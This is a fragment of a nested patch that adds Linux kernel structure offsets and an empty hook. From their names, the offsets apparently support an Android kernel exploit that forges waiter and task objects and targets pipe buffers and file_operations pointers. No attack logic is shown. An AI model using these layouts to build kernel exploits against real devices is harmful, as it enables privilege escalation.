++#define FAKE_WAITER_TREE_DEADLINE_OFF 0x20
++#define FAKE_WAITER_PI_TREE_ENTRY_OFF 0x28
++#define FAKE_WAITER_PI_TREE_PRIO_OFF 0x40
++#define FAKE_WAITER_PI_TREE_DEADLINE_OFF 0x48
++#define FAKE_WAITER_TASK_OFF 0x50
++#define FAKE_WAITER_LOCK_OFF 0x58
++#define FAKE_WAITER_WAKE_STATE_OFF 0x60
++#define FAKE_WAITER_WW_CTX_OFF 0x68
++
++#define FAKE_TASK_USAGE_OFF 0x40
++#define FAKE_TASK_PRIO_OFF 0x84
++#define FAKE_TASK_NORMAL_PRIO_OFF 0x8c
++#define FAKE_TASK_TASK_GROUP_OFF 0x348
++#define FAKE_TASK_PI_LOCK_OFF 0x90c
++#define FAKE_TASK_PI_WAITERS_OFF 0x920
++#define FAKE_TASK_PI_TOP_TASK_OFF 0x930
++#define FAKE_TASK_PI_BLOCKED_ON_OFF 0x938
++
++#define CFG_PAGE_OFF 16
++#define CFG_NEEDS_READ_FILL_OFF 80
++#define CFG_BIN_BUFFER_OFF 88
++#define CFG_BIN_BUFFER_SIZE_OFF 96
++#define CFG_CB_MAX_SIZE_OFF 100
++
++#define WQ_DFL_PWQ_OFF 0xb0
++#define PWQ_POOL_OFF 0x00
++#define PWQ_WQ_OFF 0x08
++#define PWQ_WORK_COLOR_OFF 0x10
++#define PWQ_REFCNT_OFF 0x18
++#define PWQ_NR_IN_FLIGHT_OFF 0x1c
++#define PWQ_NR_ACTIVE_OFF 0x5c
++#define PWQ_MAX_ACTIVE_OFF 0x60
++#define POOL_WORKLIST_OFF 0x28
++#define POOL_NR_IDLE_OFF 0x3c
++
++#define WORK_DATA_OFF 0x00
++#define WORK_ENTRY_OFF 0x08
++#define WORK_FUNC_OFF 0x18
++
++#define STRUCT_PAGE_SIZE 0x40
++#define STRUCT_PAGE_COMPOUND_HEAD_OFF 0x08
++#define STRUCT_SLAB_CACHE_OFF 0x08
++#define STRUCT_PAGE_TYPE_OFF 0x30
++
++#define PIPE_BUFFER_SLOTS 32
++#define PIPE_BUF_FLAG_CAN_MERGE 0x10
++
++#define FOPS_OWNER_OFF 0x00
++#define FOPS_LLSEEK_OFF 0x08
++#define FOPS_READ_OFF 0x10
++#define FOPS_WRITE_OFF 0x18
++#define FOPS_READ_ITER_OFF 0x20
++#define FOPS_WRITE_ITER_OFF 0x28
++#define FOPS_IOCTL_OFF 0x48
++#define FOPS_COMPAT_IOCTL_OFF 0x50
++#define FOPS_MMAP_OFF 0x58
++#define FOPS_OPEN_OFF 0x68
++#define FOPS_RELEASE_OFF 0x78
++#define FOPS_SPLICE_READ_OFF 0xb8
++#define FOPS_SHOW_FDINFO_OFF 0xd8
++
++#endif
+diff --git a/src/util.c b/src/util.c
+index 5f84362..ea10f5e 100644
+--- a/src/util.c
++++ b/src/util.c
+@@ -298,6 +298,9 @@ char ashmem_path[256] = "/dev/ashmem";
+ __attribute__((weak)) void app_publish_writer_started(void) {
+ }
+ 
++__attribute__((weak)) void app_publish_p0_clean(void) {
++}
++
+ __attribute__((weak)) void app_publish_slide_ready(void) {
+ }
+ 
